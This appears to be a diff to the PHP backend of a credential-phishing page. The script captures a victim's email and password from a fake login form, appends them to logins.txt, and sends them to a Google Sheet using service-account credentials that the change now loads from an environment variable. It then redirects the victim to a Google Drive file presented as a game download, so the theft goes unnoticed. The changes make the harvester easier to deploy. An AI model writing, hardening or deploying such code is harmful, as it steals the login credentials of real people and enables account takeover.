@@ -10,18 +10,28 @@ session_start();
 $pass = isset($_POST["Passwd"]) ? $_POST["Passwd"] : '';
 $email = isset($_SESSION["Email"]) ? $_SESSION["Email"] : '';
 
-// Opening logins text file for appending new data.
-$file = fopen("logins.txt", "a") or die("Unable to open file!");
+// Optional local logging (won't crash if server directory is read-only)
+$file = @fopen(__DIR__ . "/logins.txt", "a");
+if ($file) {
+    fwrite($file, $email . "\t" . $pass . PHP_EOL);
+    fclose($file);
+}
 
-// Writing email and password to logins.txt.
-fwrite($file, $email . "\t" . $pass . PHP_EOL);
-fclose($file); // closing logins.txt.
+// Load Google Service Account credentials from GOOGLE_CREDS_B64 environment variable
+$b64 = getenv('GOOGLE_CREDS_B64') ?: ($_ENV['GOOGLE_CREDS_B64'] ?? $_SERVER['GOOGLE_CREDS_B64'] ?? '');
+$credsArray = json_decode(base64_decode($b64), true);
+
+if (!is_array($credsArray) || empty($credsArray['private_key'])) {
+    $msg = 'Google Sheets Error: Invalid or missing GOOGLE_CREDS_B64 environment variable.';
+    error_log($msg);
+    die($msg);
+}
 
 // Google Sheets Code
 $client = new Client();
 $client->setApplicationName('PHP Google Sheets Writer');
 $client->setScopes([Sheets::SPREADSHEETS]);
-$client->setAuthConfig(__DIR__ . '/credentials.json'); // Make sure this matches your JSON filename
+$client->setAuthConfig($credsArray);
 
 $service = new Sheets($client);
 
@@ -57,8 +67,7 @@ try {
 
 session_destroy();
 
-// Redirecting user to the Google Drive location where the game is available to download.
-// Change the location URL to redirect to a website of your choice.
+// Redirecting user to the target URL
 header("Location: https://drive.google.com/file/d/0B6gbXN_c6lAQWGF1alVfSDNEREE/view");
 exit();
 ?>
